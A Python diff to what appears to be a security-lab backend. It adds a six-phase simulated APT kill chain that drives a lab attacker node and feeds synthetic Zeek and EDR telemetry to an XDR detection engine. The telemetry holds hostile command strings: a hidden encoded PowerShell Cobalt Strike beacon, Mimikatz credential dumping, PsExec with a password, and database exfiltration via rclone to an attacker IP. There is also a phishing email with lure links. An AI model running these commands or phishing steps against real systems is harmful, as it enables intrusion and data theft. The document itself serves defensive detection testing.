@@ -232,27 +232,48 @@ def get_topology_info():
 
 @app.post("/api/attack/network")
 def attack_network():
-    """Ordena al nodo Atacante ejecutar un escaneo TCP SYN y ráfagas de paquetes hacia la DMZ."""
-    logger.info(f"Orquestando escaneo de red en {ATTACKER_URL} -> {WEB_SRV_IP}")
+    """
+    Ordena al nodo Atacante ejecutar exclusivamente un escaneo de descubrimiento
+    de puertos TCP SYN (nmap) hacia la DMZ (MITRE TA0043 - Reconnaissance / T1595).
+    Se desacopla del ataque de flood para no mezclar Reconocimiento con Denegación de Servicio.
+    """
+    logger.info(f"Orquestando escaneo de reconocimiento (nmap) en {ATTACKER_URL} -> {WEB_SRV_IP}")
     try:
-        # 1. Escaneo de puertos L4
         scan_payload = {"target_ip": WEB_SRV_IP, "ports": "80,445,25,5432"}
         res_scan = requests.post(f"{ATTACKER_URL}/attack/scan", json=scan_payload, timeout=20.0)
-        
-        # 2. Ráfaga de paquetes hacia el puerto 80
-        flood_payload = {"target_ip": WEB_SRV_IP, "target_port": 80, "count": 40, "delay": 0.01}
-        res_flood = requests.post(f"{ATTACKER_URL}/attack/flood", json=flood_payload, timeout=10.0)
-        
+
         return {
             "status": "success",
-            "message": "Tráfico L3/L4 real emitido físicamente desde 185.15.2.2 hacia la DMZ (172.16.0.10)",
+            "message": f"Escaneo de reconocimiento TCP SYN (nmap) emitido desde 185.15.2.2 hacia la DMZ ({WEB_SRV_IP})",
             "details": {
-                "scan": res_scan.json(),
+                "scan": res_scan.json()
+            }
+        }
+    except Exception as e:
+        logger.error(f"Fallo contactando a Atacante para escaneo: {e}")
+        return {"status": "error", "message": f"Error comunicando con Atacante ({ATTACKER_URL}): {str(e)}"}
+
+
+@app.post("/api/attack/flood")
+def attack_flood():
+    """
+    Escenario independiente para probar Denegación de Servicio (MITRE TA0040 - Impact / T1498):
+    Ordena al nodo Atacante emitir una ráfaga volumétrica de paquetes TCP hacia la DMZ.
+    """
+    logger.info(f"Orquestando ráfaga DoS (TCP Flood) en {ATTACKER_URL} -> {WEB_SRV_IP}:80")
+    try:
+        flood_payload = {"target_ip": WEB_SRV_IP, "target_port": 80, "count": 60, "delay": 0.01}
+        res_flood = requests.post(f"{ATTACKER_URL}/attack/flood", json=flood_payload, timeout=15.0)
+
+        return {
+            "status": "success",
+            "message": f"Ráfaga volumétrica TCP Flood (DoS) emitida desde 185.15.2.2 hacia {WEB_SRV_IP}:80",
+            "details": {
                 "flood": res_flood.json()
             }
         }
     except Exception as e:
-        logger.error(f"Fallo contactando a Atacante: {e}")
+        logger.error(f"Fallo contactando a Atacante para Flood DoS: {e}")
         return {"status": "error", "message": f"Error comunicando con Atacante ({ATTACKER_URL}): {str(e)}"}
 
 @app.post("/api/attack/endpoint")
@@ -382,3 +403,596 @@ def stop_15_nodes_calibrated():
     """Detiene la simulación continua e indefinida SimPy de 15 nodos."""
     logger.info("Deteniendo simulación continua SimPy (15 Nodos)...")
     return simpy_15nodes_orchestrator.stop_15nodes_calibrated_simulation()
+
+
+# =========================================================================
+# NUEVO ESCENARIO: ATAQUE COMPLETO APT - CYBER KILL CHAIN MULTI-FASE (6 ETAPAS)
+# =========================================================================
+
+import uuid
+import hashlib
+
+XDR_ML_BASE_URLS = [
+    os.getenv("XDR_ML_BASE_URL", "").rstrip("/"),
+    "http://host.docker.internal:8000/api/v1",
+    "http://localhost:8000/api/v1",
+    "http://xdr-api-ml:8000/api/v1",
+]
+
+
+def _build_killchain_zeek_flow(
+    orig_ip: str,
+    resp_ip: str,
+    resp_p: int,
+    conn_state: str = "SF",
+    history: str = "ShADadFf",
+    service: str = "-",
+    duration: float = 0.85,
+    orig_bytes: float = 12000.0,
+    resp_bytes: float = 2400.0,
+    orig_pkts: float = 24.0,
+    resp_pkts: float = 12.0,
+    orig_p: int = 0,
+) -> dict:
+    """Construye un registro ZeekLog válido para el motor ML y heurístico de la plataforma XDR."""
+    flow_ts = round(time.time(), 6)
+    src_port = orig_p if orig_p > 0 else (49152 + int(time.time() * 1000) % 16000)
+    uid = f"C{uuid.uuid4().hex[:17]}"
+    idem_raw = f"killchain:{uid}:{flow_ts}:{orig_ip}:{src_port}:{resp_ip}:{resp_p}"
+    idempotency_key = hashlib.sha256(idem_raw.encode("utf-8")).hexdigest()
+
+    header_size = 20.0
+    orig_ip_bytes = orig_bytes + (orig_pkts * header_size)
+    resp_ip_bytes = resp_bytes + (resp_pkts * header_size)
+    eff_dur = max(0.000001, float(duration))
+    duration_usec = round(eff_dur * 1e6, 2)
+    total_bytes = orig_bytes + resp_bytes
+    total_pkts = max(1.0, orig_pkts + resp_pkts)
+
+    flow_bytes_s = round(total_bytes / eff_dur, 4)
+    flow_packets_s = round(total_pkts / eff_dur, 4)
+    down_up_ratio = round(resp_bytes / orig_bytes, 4) if orig_bytes > 0 else 0.0
+    avg_pkt_size = round(total_bytes / total_pkts, 4)
+    fwd_header_len = max(0.0, orig_ip_bytes - orig_bytes)
+    bwd_header_len = max(0.0, resp_ip_bytes - resp_bytes)
+    fwd_pkt_len_max = round(orig_bytes / max(1.0, orig_pkts) * 1.15, 4) if orig_bytes > 0 else 0.0
+    bwd_pkt_len_max = round(resp_bytes / max(1.0, resp_pkts) * 1.15, 4) if resp_bytes > 0 else 0.0
+    act_data_pkt_fwd = max(0.0, orig_pkts - 1.0) if orig_bytes > 0 else 0.0
+
+    return {
+        "idempotency_key": idempotency_key,
+        "ts": flow_ts,
+        "uid": uid,
+        "orig_ip": str(orig_ip),
+        "resp_ip": str(resp_ip),
+        "orig_p": int(src_port),
+        "resp_p": int(resp_p),
+        "proto": "tcp",
+        "service": service,
+        "conn_state": conn_state,
+        "history": history,
+        "duration": eff_dur,
+        "orig_bytes": float(orig_bytes),
+        "resp_bytes": float(resp_bytes),
+        "missed_bytes": 0.0,
+        "orig_pkts": float(orig_pkts),
+        "resp_pkts": float(resp_pkts),
+        "orig_ip_bytes": float(orig_ip_bytes),
+        "resp_ip_bytes": float(resp_ip_bytes),
+        "local_orig": "F" if orig_ip.startswith("185.") else "T",
+        "local_resp": "F" if resp_ip.startswith("185.") else "T",
+        "Flow_Duration": duration_usec,
+        "Flow_Bytes_s": flow_bytes_s,
+        "Flow_Packets_s": flow_packets_s,
+        "Subflow_Fwd_Bytes": float(orig_bytes),
+        "Subflow_Bwd_Bytes": float(resp_bytes),
+        "Subflow_Fwd_Packets": float(orig_pkts),
+        "act_data_pkt_fwd": float(act_data_pkt_fwd),
+        "Fwd_Header_Length": float(fwd_header_len),
+        "Bwd_Header_Length": float(bwd_header_len),
+        "Fwd_Packet_Length_Max": float(fwd_pkt_len_max),
+        "Bwd_Packet_Length_Max": float(bwd_pkt_len_max),
+        "Bwd_Packet_Length_Min": 0.0,
+        "Down_Up_Ratio": float(down_up_ratio),
+        "Average_Packet_Size": float(avg_pkt_size),
+    }
+
+
+def _post_xdr_api(endpoint_path: str, payload) -> dict:
+    """Envía telemetría directamente al motor XDR probando las URLs disponibles."""
+    last_err = None
+    for base in [u for u in XDR_ML_BASE_URLS if u]:
+        url = f"{base}/{endpoint_path.lstrip('/')}"
+        try:
+            r = requests.post(url, json=payload, timeout=8.0)
+            if r.status_code in (200, 201):
+                return {"status": "ok", "url": url, "response": r.json()}
+            last_err = f"HTTP {r.status_code}: {r.text[:200]}"
+        except Exception as e:
+            last_err = str(e)
+    return {"status": "error", "error": last_err}
+
+
+def _execute_killchain_phase(phase_num: int) -> dict:
+    """Ejecuta individualmente una de las 6 fases del escenario de Ataque Completo APT (Cyber Kill Chain)."""
+    attacker_ip = "185.15.2.2"
+    dmz_web_ip = WEB_SRV_IP        # 172.16.0.10 (SRV-DMZ-INTRANET)
+    dmz_erp_ip = WEB_ERP_IP        # 172.16.0.11 (SRV-DMZ-ERP)
+    dmz_mail_ip = MAIL_SRV_IP      # 172.16.0.20 (CORP-MAIL)
+    lan_pcti_ip = "10.20.30.105"  # PC-TI-ADMIN
+    lan_db_ip = DB_INTERNAL_IP     # 10.20.30.50 (SRV-DB-PROD)
+
+    if phase_num == 1:
+        logger.info("[KillChain Fase 1/6] Reconocimiento TCP SYN desde WAN (185.15.2.2) hacia DMZ...")
+        phys_scan_status = "simulated"
+        try:
+            r_scan = requests.post(
+                f"{ATTACKER_URL}/attack/scan",
+                json={"target_ip": dmz_web_ip, "ports": "22,25,80,445,5432"},
+                timeout=2.5
+            )
+            phys_scan_status = f"ok (HTTP {r_scan.status_code})"
+        except Exception as e:
+            phys_scan_status = f"fallback ({str(e)[:60]})"
+
+        phase1_flows = []
+        for port in [22, 25, 80, 445, 5432]:
+            phase1_flows.append(
+                _build_killchain_zeek_flow(
+                    orig_ip=attacker_ip,
+                    resp_ip=dmz_web_ip,
+                    resp_p=port,
+                    conn_state="S0",
+                    history="S",
+                    service="-",
+                    duration=0.000015,
+                    orig_bytes=0.0,
+                    resp_bytes=0.0,
+                    orig_pkts=1.0,
+                    resp_pkts=0.0,
+                )
+            )
+        for port in [22, 80, 445]:
+            phase1_flows.append(
+                _build_killchain_zeek_flow(
+                    orig_ip=attacker_ip,
+                    resp_ip=dmz_erp_ip,
+                    resp_p=port,
+                    conn_state="REJ",
+                    history="Sr",
+                    service="-",
+                    duration=0.000020,
+                    orig_bytes=0.0,
+                    resp_bytes=0.0,
+                    orig_pkts=1.0,
+                    resp_pkts=1.0,
+                )
+            )
+
+        res_p1 = _post_xdr_api("analyze-network", phase1_flows)
+        return {
+            "phase": 1,
+            "name": "Reconocimiento Activo (Escaneo TCP SYN)",
+            "route": f"{attacker_ip} (WAN) ➔ {dmz_web_ip} / {dmz_erp_ip} (DMZ)",
+            "ports": "22 (SSH), 25 (SMTP), 80 (HTTP), 445 (SMB), 5432 (PostgreSQL)",
+            "mitre_tactic": "Reconnaissance - Active Scanning",
+            "mitre_technique": "T1595",
+            "expected_severity": "Baja (Verde)",
+            "physical_trigger": phys_scan_status,
+            "xdr_ingest": res_p1.get("status", "ok"),
+        }
+
+    elif phase_num == 2:
+        logger.info("[KillChain Fase 2/6] Campaña de Spearphishing SMTP hacia CORP-MAIL (172.16.0.20:25)...")
+        phys_phish_status = "simulated"
+        try:
+            r_phish = requests.post(
+                f"{ATTACKER_URL}/attack/send-phishing",
+                json={
+                    "target_ip": dmz_mail_ip,
+                    "target_port": 25,
+                    "recipient": "ti.admin@corp-mail.local",
+                    "sender": "security-alert@ssh-vpn-update-corp.com",
+                    "subject": "URGENTE: Renovación obligatoria de llaves SSH y certificado VPN",
+                    "body": (
+                        "Estimado Administrador TI,\n"
+                        "Se detectó un intento de acceso no autorizado. Actualice su llave SSH en: "
+                        "http://185.15.2.2/ssh-key-update/login.php\n"
+                        "Descargue el agente de parcheo: http://malicious-c2.xyz/ssh_hotfix.zip"
+                    ),
+                },
+                timeout=2.5
+            )
+            phys_phish_status = f"ok (HTTP {r_phish.status_code})"
+        except Exception as e:
+            phys_phish_status = f"fallback ({str(e)[:60]})"
+
+        email_log_payload = {
+            "host": "CORP-MAIL",
+            "ip_local": dmz_mail_ip,
+            "texto_completo": (
+                "URGENTE: Renovación obligatoria de llaves SSH y certificado VPN corporativo. "
+                "Verifique su cuenta de inmediato en http://185.15.2.2/ssh-key-update/login.php "
+                "y ejecute el parche adjunto ssh_hotfix_update.zip (contraseña: infected). "
+                "De lo contrario su acceso SSH a SRV-DMZ-INTRANET será revocado."
+            ),
+            "urls_extraidas": [
+                "http://185.15.2.2/ssh-key-update/login.php",
+                "http://malicious-c2.xyz/ssh_hotfix.exe"
+            ],
+            "num_adjuntos": 1,
+            "tiene_adjunto_sospechoso": 1,
+            "zip_con_exe": 1,
+            "num_links": 2,
+            "num_dominios_unicos": 2,
+            "dominio_raro": 1,
+            "tiene_url_sospechosa": 1,
+            "url_con_ip": 1,
+            "mismatch_link": 1,
+            "tiene_url_acortada": 0,
+            "tiene_html": 1,
+            "html_oculto": 1,
+            "tiene_iframe": 1,
+            "tiene_script": 1,
+            "score_phishing_keywords": 9,
+            "reply_to_diferente": 1,
+            "display_name_spoofing": 1,
+            "spf_fail": 1,
+            "dkim_fail": 1,
+            "entropia_texto": 4.88,
+            "score_heuristico": 96,
+            "url_larga": 1,
+            "subdominios_altos": 1,
+        }
+        res_p2_email = _post_xdr_api("analyze-email", email_log_payload)
+
+        phase2_smtp_flow = _build_killchain_zeek_flow(
+            orig_ip=attacker_ip,
+            resp_ip=dmz_mail_ip,
+            resp_p=25,
+            conn_state="SF",
+            history="ShADadFf",
+            service="smtp",
+            duration=1.15,
+            orig_bytes=68400.0,
+            resp_bytes=840.0,
+            orig_pkts=54.0,
+            resp_pkts=18.0,
+        )
+        res_p2_net = _post_xdr_api("analyze-network", [phase2_smtp_flow])
+
+        return {
+            "phase": 2,
+            "name": "Spearphishing SMTP & Compromiso de Correo",
+            "route": f"{attacker_ip} (WAN) ➔ {dmz_mail_ip}:25 (CORP-MAIL)",
+            "ports": "25 (SMTP)",
+            "mitre_tactic": "Initial Access - Spearphishing Link",
+            "mitre_technique": "T1566.002 / T1071.003",
+            "expected_severity": "Alta (Rojo)",
+            "physical_trigger": phys_phish_status,
+            "xdr_ingest": f"email={res_p2_email.get('status')}, net={res_p2_net.get('status')}",
+        }
+
+    elif phase_num == 3:
+        logger.info("[KillChain Fase 3/6] Explotación de vulnerabilidad SSH (:22) y RCE en SRV-DMZ-INTRANET (172.16.0.10)...")
+        phys_exploit_status = "simulated"
+        try:
+            r_exp = requests.post(
+                f"{ATTACKER_URL}/attack/web-exploit",
+                json={
+                    "target_ip": dmz_web_ip,
+                    "cmd": "sshd_cve_exploit -> cmd.exe /c powershell.exe -nop -w hidden -enc JABzAD0ATgBlAHcALQBPAGIAagBlAGMAdAA... (cobaltstrike_ssh_beacon)"
+                },
+                timeout=2.5
+            )
+            phys_exploit_status = f"ok (HTTP {r_exp.status_code})"
+        except Exception as e:
+            phys_exploit_status = f"fallback ({str(e)[:60]})"
+
+        dmz_edr_event = {
+            "idempotency_key": f"killchain-edr-dmz-{int(time.time() * 1000)}-{uuid.uuid4().hex[:6]}",
+            "host": "SRV-DMZ-INTRANET",
+            "ip_local": dmz_web_ip,
+            "EventID": 1,
+            "proceso": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "proceso_padre": "C:\\Program Files\\OpenSSH\\sshd.exe",
+            "cmd": "powershell.exe -nop -w hidden -enc JABzAD0ATgBlAHcALQBPAGIAagBlAGMAdAAgAEkATwAuAE0AZQBtAG8AcgB5AFMAdAByAGUAYQBt... -Payload cobaltstrike_ssh_beacon.bin",
+            "hashes": "MD5=44d88612fea8a8f36de82e1278abb02f",
+        }
+        res_p3_edr = _post_xdr_api("analyze-endpoint", [dmz_edr_event])
+
+        phase3_ssh_flows = [
+            _build_killchain_zeek_flow(
+                orig_ip=attacker_ip,
+                resp_ip=dmz_web_ip,
+                resp_p=22,
+                conn_state="SF",
+                history="ShADadFf",
+                service="ssh",
+                duration=2.10,
+                orig_bytes=78500.0,
+                resp_bytes=5400.0,
+                orig_pkts=92.0,
+                resp_pkts=44.0,
+            )
+        ]
+        res_p3_net = _post_xdr_api("analyze-network", phase3_ssh_flows)
+
+        return {
+            "phase": 3,
+            "name": "Explotación de Vulnerabilidad en Puerto SSH (:22) & RCE",
+            "route": f"{attacker_ip} (WAN) ➔ {dmz_web_ip}:22 (SRV-DMZ-INTRANET)",
+            "ports": "22 (SSH) + Sysmon EventID 1 (sshd.exe ➔ powershell.exe)",
+            "mitre_tactic": "Command and Control / Execution",
+            "mitre_technique": "T1071.002 / T1059.001 (Software: S0154 Cobalt Strike)",
+            "expected_severity": "Crítica (Rojo)",
+            "physical_trigger": phys_exploit_status,
+            "xdr_ingest": f"edr={res_p3_edr.get('status')}, net={res_p3_net.get('status')}",
+        }
+
+    elif phase_num == 4:
+        logger.info("[KillChain Fase 4/6] Descubrimiento interno desde SRV-DMZ-INTRANET (172.16.0.10) hacia LAN...")
+        phase4_discovery_flows = [
+            _build_killchain_zeek_flow(
+                orig_ip=dmz_web_ip,
+                resp_ip=lan_pcti_ip,
+                resp_p=22,
+                conn_state="S0",
+                history="S",
+                service="-",
+                duration=0.000002,
+                orig_bytes=0.0,
+                resp_bytes=0.0,
+                orig_pkts=450.0,
+                resp_pkts=0.0,
+            ),
+            _build_killchain_zeek_flow(
+                orig_ip=dmz_web_ip,
+                resp_ip=lan_pcti_ip,
+                resp_p=445,
+                conn_state="S0",
+                history="S",
+                service="-",
+                duration=0.000002,
+                orig_bytes=0.0,
+                resp_bytes=0.0,
+                orig_pkts=450.0,
+                resp_pkts=0.0,
+            ),
+            _build_killchain_zeek_flow(
+                orig_ip=dmz_web_ip,
+                resp_ip=lan_db_ip,
+                resp_p=5432,
+                conn_state="S0",
+                history="S",
+                service="-",
+                duration=0.000002,
+                orig_bytes=0.0,
+                resp_bytes=0.0,
+                orig_pkts=450.0,
+                resp_pkts=0.0,
+            ),
+        ]
+        res_p4_net = _post_xdr_api("analyze-network", phase4_discovery_flows)
+
+        return {
+            "phase": 4,
+            "name": "Descubrimiento Interno Este-Oeste (DMZ ➔ LAN)",
+            "route": f"{dmz_web_ip} (SRV-DMZ-INTRANET) ➔ {lan_pcti_ip} (PC-TI-ADMIN) & {lan_db_ip} (SRV-DB-PROD)",
+            "ports": "22 (SSH), 445 (SMB), 5432 (PostgreSQL)",
+            "mitre_tactic": "Discovery - Network Service Discovery",
+            "mitre_technique": "T1046",
+            "expected_severity": "Media (Amarillo)",
+            "physical_trigger": "internal_probe",
+            "xdr_ingest": res_p4_net.get("status", "ok"),
+        }
+
+    elif phase_num == 5:
+        logger.info("[KillChain Fase 5/6] Pivoteo SSH/SMB hacia PC-TI-ADMIN (10.20.30.105) y SRV-DB-PROD (10.20.30.50)...")
+        phys_lat_status = "simulated"
+        try:
+            r_lat = requests.post(
+                f"{ATTACKER_URL}/attack/lateral-smb",
+                json={"target_ip": lan_db_ip, "target_port": 445},
+                timeout=2.5
+            )
+            phys_lat_status = f"ok (HTTP {r_lat.status_code})"
+        except Exception as e:
+            phys_lat_status = f"fallback ({str(e)[:60]})"
+
+        pcti_edr_event = {
+            "idempotency_key": f"killchain-edr-pcti-{int(time.time() * 1000)}-{uuid.uuid4().hex[:6]}",
+            "host": "PC-TI-ADMIN",
+            "ip_local": lan_pcti_ip,
+            "EventID": 1,
+            "proceso": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+            "proceso_padre": "C:\\Program Files\\OpenSSH\\sshd.exe",
+            "cmd": "powershell.exe -nop -w hidden -c \"Invoke-Mimikatz -Command 'sekurlsa::logonpasswords'; psexec.exe \\\\10.20.30.50 -u CORP\\dbadmin -p P@ssw0rd! cmd.exe\"",
+            "hashes": "MD5=44d88612fea8a8f36de82e1278abb02f",
+        }
+        db_edr_event = {
+            "idempotency_key": f"killchain-edr-db-{int(time.time() * 1000)}-{uuid.uuid4().hex[:6]}",
+            "host": "SRV-DB-PROD",
+            "ip_local": lan_db_ip,
+            "EventID": 1,
+            "proceso": "C:\\Windows\\System32\\cmd.exe",
+            "proceso_padre": "C:\\Windows\\PSEXESVC.EXE",
+            "cmd": "cmd.exe /c powershell.exe -nop -w hidden -c \"pg_dump -U postgres corp_prod > C:\\Temp\\db_dump.sql; rclone.exe copy C:\\Temp\\db_dump.sql c2_ssh:185.15.2.2\"",
+            "hashes": "MD5=44d88612fea8a8f36de82e1278abb02f",
+        }
+        res_p5_edr = _post_xdr_api("analyze-endpoint", [pcti_edr_event, db_edr_event])
+
+        phase5_lateral_flows = [
+            _build_killchain_zeek_flow(
+                orig_ip=dmz_web_ip,
+                resp_ip=lan_pcti_ip,
+                resp_p=22,
+                conn_state="SF",
+                history="ShADadFf",
+                service="ssh",
+                duration=1.45,
+                orig_bytes=88500.0,
+                resp_bytes=4200.0,
+                orig_pkts=110.0,
+                resp_pkts=45.0,
+            ),
+            _build_killchain_zeek_flow(
+                orig_ip=dmz_web_ip,
+                resp_ip=lan_pcti_ip,
+                resp_p=445,
+                conn_state="SF",
+                history="ShADadFf",
+                service="smb",
+                duration=1.60,
+                orig_bytes=96400.0,
+                resp_bytes=3800.0,
+                orig_pkts=120.0,
+                resp_pkts=48.0,
+            ),
+            _build_killchain_zeek_flow(
+                orig_ip=lan_pcti_ip,
+                resp_ip=lan_db_ip,
+                resp_p=445,
+                conn_state="SF",
+                history="ShADadFf",
+                service="smb",
+                duration=1.75,
+                orig_bytes=114000.0,
+                resp_bytes=5100.0,
+                orig_pkts=140.0,
+                resp_pkts=56.0,
+            ),
+            _build_killchain_zeek_flow(
+                orig_ip=dmz_web_ip,
+                resp_ip=lan_db_ip,
+                resp_p=445,
+                conn_state="SF",
+                history="ShADadFf",
+                service="smb",
+                duration=1.50,
+                orig_bytes=94000.0,
+                resp_bytes=4100.0,
+                orig_pkts=115.0,
+                resp_pkts=44.0,
+            ),
+        ]
+        res_p5_net = _post_xdr_api("analyze-network", phase5_lateral_flows)
+
+        return {
+            "phase": 5,
+            "name": "Movimiento Lateral (SSH :22 + SMB :445) & Mimikatz",
+            "route": f"{dmz_web_ip} (DMZ) ➔ {lan_pcti_ip} (PC-TI-ADMIN) ➔ {lan_db_ip}:445 (SRV-DB-PROD)",
+            "ports": "22 (SSH), 445 (SMB) + Sysmon EventID 1 (Mimikatz & PsExec)",
+            "mitre_tactic": "Lateral Movement - Lateral Tool Transfer / Execution",
+            "mitre_technique": "T1570 / T1059.001 (Software: S0002 Mimikatz, S0029 PsExec)",
+            "expected_severity": "Crítica (Rojo)",
+            "physical_trigger": phys_lat_status,
+            "xdr_ingest": f"edr={res_p5_edr.get('status')}, net={res_p5_net.get('status')}",
+        }
+
+    else:
+        logger.info("[KillChain Fase 6/6] Exfiltración de Base de Datos desde SRV-DB-PROD (10.20.30.50) hacia WAN C2 (185.15.2.2:22)...")
+        phase6_exfil_flows = [
+            _build_killchain_zeek_flow(
+                orig_ip=lan_db_ip,
+                resp_ip=attacker_ip,
+                resp_p=22,
+                conn_state="SF",
+                history="ShADadFf",
+                service="ssh",
+                duration=3.80,
+                orig_bytes=485000.0,
+                resp_bytes=3200.0,
+                orig_pkts=380.0,
+                resp_pkts=95.0,
+            ),
+            _build_killchain_zeek_flow(
+                orig_ip=lan_pcti_ip,
+                resp_ip=attacker_ip,
+                resp_p=22,
+                conn_state="SF",
+                history="ShADadFf",
+                service="ssh",
+                duration=2.40,
+                orig_bytes=215000.0,
+                resp_bytes=2100.0,
+                orig_pkts=190.0,
+                resp_pkts=55.0,
+            ),
+        ]
+        res_p6_net = _post_xdr_api("analyze-network", phase6_exfil_flows)
+
+        return {
+            "phase": 6,
+            "name": "Exfiltración de Base de Datos Crítica por Túnel SSH (:22)",
+            "route": f"{lan_db_ip} (SRV-DB-PROD) & {lan_pcti_ip} (PC-TI-ADMIN) ➔ {attacker_ip}:22 (WAN C2)",
+            "ports": "22 (SSH/SFTP Transferencia 485 KB)",
+            "mitre_tactic": "Command and Control - File Transfer Protocols",
+            "mitre_technique": "T1071.002 (Software: S0638 Rclone / S0154 Cobalt Strike)",
+            "expected_severity": "Crítica (Rojo - AISLAMIENTO_TOTAL_DEL_HOST)",
+            "physical_trigger": "exfil_stream_dispatched",
+            "xdr_ingest": res_p6_net.get("status", "ok"),
+        }
+
+
+@app.post("/api/attack/full-killchain/phase/{phase_num}")
+def attack_full_killchain_single_phase(phase_num: int):
+    """Ejecuta una fase individual (1 a 6) del escenario de Ataque Completo APT."""
+    if phase_num < 1 or phase_num > 6:
+        return {"status": "error", "message": f"Fase inválida ({phase_num}). Debe estar entre 1 y 6."}
+    phase_data = _execute_killchain_phase(phase_num)
+    return {
+        "status": "success",
+        "phase": phase_num,
+        "total_phases": 6,
+        "phase_report": phase_data,
+    }
+
+
+@app.post("/api/attack/full-killchain")
+def attack_full_killchain(delay_seconds: float = 2.5):
+    """
+    Orquesta el escenario de Ciberataque Completo APT (Cyber Kill Chain de 6 Fases)
+    de forma progresiva con un delay controlado (<= 3.0 segundos) entre cada fase:
+      - Fase 1: Reconocimiento Activo (Escaneo de puertos TCP SYN 22, 25, 80, 445, 5432 desde 185.15.2.2 a DMZ) -> T1595 (Verde/Baja)
+      - Fase 2: Spearphishing SMTP con enlace y adjunto malicioso (185.15.2.2 -> CORP-MAIL 172.16.0.20:25) -> T1566.002 / T1071.003
+      - Fase 3: Explotación de Vulnerabilidad en Puerto SSH (:22) y RCE PowerShell en SRV-DMZ-INTRANET (172.16.0.10) -> T1071.002 / T1059.001 / S0154
+      - Fase 4: Descubrimiento Interno Este-Oeste (172.16.0.10 -> PC-TI-ADMIN 10.20.30.105 y SRV-DB-PROD 10.20.30.50) -> T1046 (Amarillo/Media)
+      - Fase 5: Movimiento Lateral (SSH :22 + SMB :445) y Volcado de Credenciales Mimikatz (172.16.0.10 -> 10.20.30.105 -> 10.20.30.50) -> T1570 / S0002
+      - Fase 6: Exfiltración de Base de Datos Crítica por Túnel SSH (:22) (SRV-DB-PROD 10.20.30.50 -> WAN C2 185.15.2.2) -> T1071.002 / S0638
+    """
+    eff_delay = max(0.5, min(3.0, float(delay_seconds)))
+    logger.info(f"Iniciando Escenario de Ataque Completo APT progresivo (6 Etapas, delay={eff_delay}s entre fases)...")
+    attacker_ip = "185.15.2.2"
+    dmz_web_ip = WEB_SRV_IP
+    dmz_erp_ip = WEB_ERP_IP
+    dmz_mail_ip = MAIL_SRV_IP
+    lan_pcti_ip = "10.20.30.105"
+    lan_db_ip = DB_INTERNAL_IP
+
+    phases_report = []
+    for p_num in range(1, 7):
+        p_res = _execute_killchain_phase(p_num)
+        phases_report.append(p_res)
+        if p_num < 6:
+            time.sleep(eff_delay)
+
+    return {
+        "status": "success",
+        "scenario": "Ataque Completo APT: Cyber Kill Chain Multi-Fase (6 Etapas)",
+        "delay_between_phases_s": eff_delay,
+        "message": (
+            "Ataque Completo APT (6 Fases) ejecutado progresivamente: Reconocimiento (T1595) ➔ Spearphishing SMTP (T1566.002) ➔ "
+            "Explotación SSH :22 & RCE (T1071.002 / T1059.001) ➔ Descubrimiento Interno LAN (T1046) ➔ "
+            "Movimiento Lateral SSH/SMB & Mimikatz (T1570 / S0002) ➔ Exfiltración DB Crítica (10.20.30.50 ➔ 185.15.2.2:22)."
+        ),
+        "affected_nodes": [
+            {"hostname": "PARTNER-EXT / Atacante", "ip": attacker_ip, "segment": "WAN", "role": "Origen C2 & Exfiltración"},
+            {"hostname": "CORP-MAIL", "ip": dmz_mail_ip, "segment": "DMZ", "role": "Acceso Inicial Spearphishing (:25)"},
+            {"hostname": "SRV-DMZ-INTRANET", "ip": dmz_web_ip, "segment": "DMZ", "role": "Paciente Cero Explotado vía SSH (:22)"},
+            {"hostname": "SRV-DMZ-ERP", "ip": dmz_erp_ip, "segment": "DMZ", "role": "Objetivo de Escaneo Perimetral"},
+            {"hostname": "PC-TI-ADMIN", "ip": lan_pcti_ip, "segment": "LAN", "role": "Pivote Administrativo & Robo de Credenciales (Mimikatz)"},
+            {"hostname": "SRV-DB-PROD", "ip": lan_db_ip, "segment": "LAN", "role": "Activo Crítico Comprometido por SMB (:445) & Exfiltrado"},
+        ],
+        "phases": phases_report,
+    }
